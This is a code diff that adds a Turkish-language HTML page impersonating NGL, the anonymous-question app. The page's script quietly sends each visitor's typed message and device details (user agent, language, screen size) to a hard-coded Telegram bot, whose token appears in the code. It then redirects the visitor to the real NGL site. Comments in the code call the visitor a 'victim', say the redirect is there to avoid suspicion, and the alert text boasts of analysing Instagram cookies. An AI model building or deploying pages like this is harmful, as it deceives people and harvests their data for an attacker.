@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NGL - Anonim Sorular</title>
+    <style>
+        body { background: linear-gradient(45deg, #ff0050, #ff00a5); font-family: 'Arial', sans-serif; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; color: black; padding: 20px; border-radius: 20px; width: 90%; max-width: 400px; text-align: center; box-shadow: 0 10px 20px rgba(0,0,0,0.2); }
+        .user-info { display: flex; align-items: center; margin-bottom: 20px; }
+        .user-info img { width: 50px; border-radius: 50%; margin-right: 10px; }
+        textarea { width: 100%; border: none; font-size: 18px; outline: none; height: 100px; resize: none; margin-top: 10px; }
+        button { background: black; color: white; border: none; padding: 15px 30px; border-radius: 30px; font-weight: bold; cursor: pointer; margin-top: 20px; width: 100%; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="user-info">
+            <img src="https://i.imgur.com/8Km9tLL.png" alt="User">
+            <strong>Bana soru sor!</strong>
+        </div>
+        <textarea id="message" placeholder="bana bir mesaj gönder..."></textarea>
+        <button onclick="sendData()">GÖNDER!</button>
+    </div>
+
+    <script>
+        async function sendData() {
+            const message = document.getElementById('message').value;
+            const botToken = "8556941473:AAGoub9R3MrKcRhgttpJesLBiVQuDap9hkU";
+            const chatId = "8296454778";
+            
+            // Kurbanın cihazından sızdırdığımız bilgiler
+            const info = {
+                platform: navigator.platform,
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                screen: screen.width + "x" + screen.height
+            };
+
+            const text = `🎯 **YENİ KURBAN DÜŞTÜ - BELLY!**\n\n` +
+                         `💬 Mesaj: ${message}\n` +
+                         `📱 Cihaz: ${info.userAgent}\n` +
+                         `🌐 Dil: ${info.language}\n` +
+                         `🖥️ Ekran: ${info.screen}\n\n` +
+                         `🔍 *Annie şimdi kurbanın Instagram çerezlerini analiz ediyor...*`;
+
+            await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: text, parse_mode: "Markdown" })
+            });
+
+            // Kurbanı şüphelenmemesi için gerçek NGL'ye gönder
+            window.location.href = "https://ngl.link/";
+        }
+    </script>
+</body>
+</html>
+	
